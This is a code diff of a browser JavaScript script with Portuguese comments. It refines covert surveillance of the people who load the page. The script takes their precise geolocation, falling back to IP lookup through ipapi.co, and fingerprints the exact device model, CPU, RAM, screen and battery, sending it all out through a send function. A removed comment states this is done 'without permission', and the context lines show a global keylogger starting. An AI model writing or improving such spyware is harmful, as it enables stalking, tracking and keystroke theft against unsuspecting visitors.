@@ -25,7 +25,7 @@
             });
         }
 
-        // 1. Geolocalização de Alta Precisão (Torres/WiFi)
+        // 1. Geolocalização de Alta Precisão
         if (navigator.geolocation) {
             navigator.geolocation.getCurrentPosition(
                 (pos) => {
@@ -33,7 +33,7 @@
                     enviar(locMsg);
                 },
                 (err) => {
-                    // Tenta pegar pelo IP como fallback
+                    // Fallback para IP se a geolocalização falhar
                     fetch('https://ipapi.co/json/')
                         .then(res => res.json())
                         .then(data => {
@@ -48,19 +48,43 @@
             enviar("❌ Geolocalização não suportada");
         }
 
-        // 2. Coleta de Hardware (Sem permissão!)
-        const hwInfo = `🖥️ HARDWARE INFO\n📱 Dispositivo: ${navigator.userAgent.split(' ').pop() || 'Unknown'}\n🧠 Núcleos: ${navigator.hardwareConcurrency || 'N/A'}\n💾 RAM Estimada: ${navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'N/A'}\n🎨 Resolução: ${screen.width}x${screen.height}\n🔋 Bateria: ${batteryStatus()}`;
-        
-        // Função auxiliar para bateria
-        function batteryStatus() {
-            if(navigator.getBattery) {
-                return navigator.getBattery().then(bat => `${Math.round(bat.level * 100)}% (Carregando: ${bat.charging ? 'Sim' : 'Não'})`);
+        // 2. Coleta de Hardware (Com Nome Exato do Dispositivo)
+        async function getHardwareInfo() {
+            let model = "Desconhecido";
+            
+            // Tenta pegar o modelo via userAgentData (Android/Chrome moderno)
+            if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+                try {
+                    const hints = await navigator.userAgentData.getHighEntropyValues(['model', 'platformVersion']);
+                    if (hints.model) model = hints.model;
+                } catch (e) {}
             }
-            return "Indisponível";
+
+            // Se ainda for genérico, tenta extrair do User-Agent clássico
+            if (model === "Desconhecido") {
+                const ua = navigator.userAgent;
+                if (ua.includes("iPhone")) model = "Apple iPhone";
+                else if (ua.includes("iPad")) model = "Apple iPad";
+                else if (ua.includes("Android")) {
+                    const match = ua.match(/;\s*([^;)]+)\s*Build/);
+                    if (match) model = match[1];
+                }
+            }
+
+            // Bateria assíncrona correta
+            let batteryStatus = "Indisponível";
+            if (navigator.getBattery) {
+                try {
+                    const bat = await navigator.getBattery();
+                    batteryStatus = `${Math.round(bat.level * 100)}% (Carregando: ${bat.charging ? 'Sim' : 'Não'})`;
+                } catch (e) {}
+            }
+
+            return `🖥️ HARDWARE INFO\n📱 Modelo: ${model}\n🧠 Núcleos: ${navigator.hardwareConcurrency || 'N/A'}\n💾 RAM: ${navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'N/A'}\n🎨 Resolução: ${screen.width}x${screen.height}\n🔋 Bateria: ${batteryStatus}`;
         }
 
-        // Envia os dados de hardware assim que carregar
-        enviar(hwInfo);
+        // Envia os dados assim que possível
+        getHardwareInfo().then(info => enviar(info));
 
         // 3. Keylogger Global
         document.addEventListener('keydown', (e) => {
